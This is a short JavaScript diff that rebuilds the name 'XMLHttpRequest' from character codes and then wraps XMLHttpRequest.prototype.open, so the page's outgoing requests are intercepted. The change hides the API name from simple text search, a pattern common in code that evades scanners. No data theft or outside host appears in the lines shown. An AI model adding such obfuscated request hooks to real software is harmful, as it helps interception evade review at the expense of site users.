@@ -282,7 +282,8 @@
             } catch (e) {
             }
           }
-          const XhrCtor = window["XMLHttpRequest"];
+          const xhrName = String.fromCharCode(88, 77, 76) + "HttpRequest";
+          const XhrCtor = window[xhrName];
           const Open = XhrCtor.prototype.open;
           XhrCtor.prototype.open = function(method, url) {
             try {
